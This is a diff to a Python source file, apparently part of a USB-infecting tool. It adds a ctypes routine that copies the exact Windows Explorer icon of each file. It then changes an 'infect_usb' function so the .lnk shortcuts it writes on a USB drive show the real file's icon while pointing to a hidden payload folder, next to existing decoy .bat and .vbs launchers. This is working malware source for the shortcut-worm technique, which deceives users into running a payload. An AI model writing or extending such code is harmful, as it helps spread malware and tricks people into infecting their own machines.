@@ -579,6 +579,110 @@ def _contenido_decoy_launcher_vbs() -> str:
     )
 
 
+def _extraer_icono_archivo(ruta: Path, destino_ico: Path) -> bool:
+    """Extrae el HICON exacto que Windows Explorer muestra para cualquier archivo/carpeta y lo guarda como .ico."""
+    import struct
+    import sys
+    if sys.platform != "win32":
+        return False
+    try:
+        import ctypes
+        import ctypes.wintypes as wt
+
+        shell32 = ctypes.windll.shell32
+        user32 = ctypes.windll.user32
+        gdi32 = ctypes.windll.gdi32
+        gdi32.GetObjectW.argtypes = [wt.HANDLE, ctypes.c_int, ctypes.c_void_p]
+        gdi32.GetDIBits.argtypes = [wt.HDC, wt.HBITMAP, wt.UINT, wt.UINT, ctypes.c_void_p, ctypes.c_void_p, wt.UINT]
+        gdi32.DeleteObject.argtypes = [wt.HANDLE]
+        user32.GetIconInfo.argtypes = [wt.HICON, ctypes.c_void_p]
+        user32.DestroyIcon.argtypes = [wt.HICON]
+        user32.GetDC.argtypes = [wt.HWND]
+        user32.GetDC.restype = wt.HDC
+        user32.ReleaseDC.argtypes = [wt.HWND, wt.HDC]
+
+        class _SHFILEINFOW(ctypes.Structure):
+            _fields_ = [
+                ("hIcon", wt.HICON), ("iIcon", ctypes.c_int), ("dwAttributes", wt.DWORD),
+                ("szDisplayName", wt.WCHAR * 260), ("szTypeName", wt.WCHAR * 80),
+            ]
+
+        class _ICONINFO(ctypes.Structure):
+            _fields_ = [
+                ("fIcon", wt.BOOL), ("xHotspot", wt.DWORD), ("yHotspot", wt.DWORD),
+                ("hbmMask", wt.HBITMAP), ("hbmColor", wt.HBITMAP),
+            ]
+
+        class _BITMAP(ctypes.Structure):
+            _fields_ = [
+                ("bmType", wt.LONG), ("bmWidth", wt.LONG), ("bmHeight", wt.LONG),
+                ("bmWidthBytes", wt.LONG), ("bmPlanes", wt.WORD), ("bmBitsPixel", wt.WORD),
+                ("bmBits", ctypes.c_void_p),
+            ]
+
+        class _BITMAPINFOHEADER(ctypes.Structure):
+            _fields_ = [
+                ("biSize", wt.DWORD), ("biWidth", wt.LONG), ("biHeight", wt.LONG),
+                ("biPlanes", wt.WORD), ("biBitCount", wt.WORD), ("biCompression", wt.DWORD),
+                ("biSizeImage", wt.DWORD), ("biXPelsPerMeter", wt.LONG),
+                ("biYPelsPerMeter", wt.LONG), ("biClrUsed", wt.DWORD), ("biClrImportant", wt.DWORD),
+            ]
+
+        sfi = _SHFILEINFOW()
+        if not shell32.SHGetFileInfoW(str(ruta), 0, ctypes.byref(sfi), ctypes.sizeof(sfi), 0x100) or not sfi.hIcon:
+            return False
+        ii = _ICONINFO()
+        if not user32.GetIconInfo(sfi.hIcon, ctypes.byref(ii)):
+            user32.DestroyIcon(sfi.hIcon)
+            return False
+        try:
+            bm = _BITMAP()
+            hbm = ii.hbmColor or ii.hbmMask
+            gdi32.GetObjectW(hbm, ctypes.sizeof(bm), ctypes.byref(bm))
+            w, h = int(bm.bmWidth), int(bm.bmHeight)
+            if w <= 0 or h <= 0:
+                return False
+            bih = _BITMAPINFOHEADER()
+            bih.biSize = ctypes.sizeof(_BITMAPINFOHEADER)
+            bih.biWidth = w
+            bih.biHeight = h
+            bih.biPlanes = 1
+            bih.biBitCount = 32
+            bih.biCompression = 0
+            buf = (ctypes.c_ubyte * (w * h * 4))()
+            hdc = user32.GetDC(0)
+            gdi32.GetDIBits(hdc, hbm, 0, h, buf, ctypes.byref(bih), 0)
+            user32.ReleaseDC(0, hdc)
+            pixels = bytes(buf)
+            bih_ico = _BITMAPINFOHEADER()
+            bih_ico.biSize = ctypes.sizeof(_BITMAPINFOHEADER)
+            bih_ico.biWidth = w
+            bih_ico.biHeight = h * 2
+            bih_ico.biPlanes = 1
+            bih_ico.biBitCount = 32
+            bih_ico.biCompression = 0
+            bih_ico.biSizeImage = len(pixels)
+            and_row = ((w + 31) // 32) * 4
+            and_mask = b"\x00" * (and_row * h)
+            dib = bytes(bih_ico) + pixels + and_mask
+            icondir = struct.pack("<HHH", 0, 1, 1)
+            entry = struct.pack(
+                "<BBBBHHII",
+                w if w < 256 else 0, h if h < 256 else 0, 0, 0, 1, 32, len(dib), 6 + 16,
+            )
+            destino_ico.parent.mkdir(parents=True, exist_ok=True)
+            destino_ico.write_bytes(icondir + entry + dib)
+            return True
+        finally:
+            if ii.hbmColor:
+                gdi32.DeleteObject(ii.hbmColor)
+            if ii.hbmMask:
+                gdi32.DeleteObject(ii.hbmMask)
+            user32.DestroyIcon(sfi.hIcon)
+    except Exception:
+        return False
+
+
 def _limpiar_icon_location(raw: str) -> str | None:
     """Normaliza un DefaultIcon del registro; descarta %1, UWP @{...} y rutas inexistentes."""
     val = str(raw or "").strip()
@@ -844,9 +948,14 @@ def infect_usb(usb: Path, source: Path | None = None,
         if items_para_lnk:
             _escribir_en_usb_resilente(payload / "decoy-launch.bat", _contenido_decoy_launcher_bat())
             _escribir_en_usb_resilente(payload / "decoy-launch.vbs", _contenido_decoy_launcher_vbs())
+            icons_dir = payload / "icons"
             specs_lnk: list[tuple[Path, str, str]] = []
             for item in items_para_lnk:
-                icono = _icono_para_ruta(item)
+                ico_path = icons_dir / f"{item.name}.ico"
+                if _extraer_icono_archivo(item, ico_path):
+                    icono = f"{ico_path},0"
+                else:
+                    icono = _icono_para_ruta(item)
                 rel_target = f"{PAYLOAD_DIRNAME}\\{PAYLOAD_HIDDEN_SUBDIRNAME}\\{item.name}"
                 specs_lnk.append((usb / f"{item.name}.lnk", rel_target, icono))
             esperados_decoys = len(specs_lnk)
